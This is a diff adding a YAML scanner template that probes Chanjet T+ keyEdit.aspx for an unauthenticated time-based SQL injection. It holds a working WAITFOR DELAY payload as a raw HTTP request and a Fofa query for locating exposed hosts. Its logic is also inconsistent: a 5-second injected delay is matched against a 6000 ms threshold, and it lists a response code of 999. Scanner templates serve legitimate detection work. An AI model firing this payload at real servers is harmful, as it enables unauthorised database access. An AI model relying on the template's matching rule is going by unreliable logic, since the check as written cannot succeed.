@@ -1,0 +1,64 @@
+Id:
+VulnIde: 'vuln-Tss-1204-3'
+Name: '用友畅捷通T+ keyEdit.aspx sql注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/tplus/UFAQD/keyEdit.aspx?KeyID=1'';1--&preload=1'
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: GET
+    Url: '/tplus/UFAQD/keyEdit.aspx?KeyID=1'';WAITFOR DELAY ''0:0:5''--&preload=1'
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 6000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】漏洞说明
+
+  畅捷通T+的/tplus/UFAQD/keyEdit.aspx接口处未对用户的输入进行过滤和校验，未经身份验证的攻击者可以利用SQL注入漏洞获取数据库中的信息。
+
+  Fofa语法
+
+  app="畅捷通-TPlus"
+
+  漏洞POC
+
+  GET /tplus/UFAQD/keyEdit.aspx?KeyID=1';WAITFOR DELAY '0:0:5'--&preload=1 HTTP/1.1
+
+  响应代码特征
+
+  999
+
+  响应内容特征
+
+  暂无
+
+  上传文件定位
+
+  暂无
+  【判定依据（耗时基线）】第二步带延时 payload（`WAITFOR DELAY '0:0:5'`），耗时 ≥ 第一步基线耗时 + 6000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+  【已知边界】目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+  【语料来源】xsssql（xsssql/aid-41489）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
